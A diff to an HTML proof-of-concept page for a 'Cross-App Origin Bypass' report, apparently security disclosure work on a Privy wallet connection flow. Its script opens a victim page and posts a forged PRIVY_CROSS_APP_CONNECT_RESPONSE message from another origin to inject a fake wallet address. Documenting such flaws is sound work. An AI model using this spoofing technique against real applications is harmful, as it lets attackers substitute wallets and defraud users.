@@ -1,16 +1,24 @@
 <!doctype html>
 <html>
   <head>
-    <title>Attacker Page</title>
+    <title>Attacker Page — Report 1</title>
   </head>
   <body style="font-family: monospace; padding: 20px">
-    <h2>Attacker Page</h2>
+    <h2>Report 1: Cross-App Origin Bypass</h2>
+    <p>Injects fake PRIVY_CROSS_APP_CONNECT_RESPONSE from a different origin</p>
 
-    <input id="victim-url" value="http://localhost:3000" style="width: 300px" />
+    <input id="victim-url" value="https://poc-privy.vercel.app" style="width: 300px" />
     <br /><br />
     <button id="btn-open">Open Victim Page</button>
     <button id="btn-spoof">Inject Fake Wallet</button>
     <pre id="log"></pre>
+
+    <hr />
+    <p>Other PoCs:
+      <a href="report3.html">Report 3</a> |
+      <a href="report4.html">Report 4</a> |
+      <a href="report5.html">Report 5</a>
+    </p>
 
     <script>
       var log = document.getElementById("log");
@@ -27,7 +35,7 @@
 
       document.getElementById("btn-spoof").onclick = function () {
         if (!victim) {
-          print("open victim");
+          print("Open victim first");
           return;
         }
 
@@ -39,7 +47,7 @@
         };
 
         victim.postMessage(payload, "*");
-        print("sent PRIVY_CROSS_APP_CONNECT_RESPONSE");
+        print("Sent PRIVY_CROSS_APP_CONNECT_RESPONSE");
         print("  address: " + payload.address);
         print("  from origin: " + location.origin);
       };
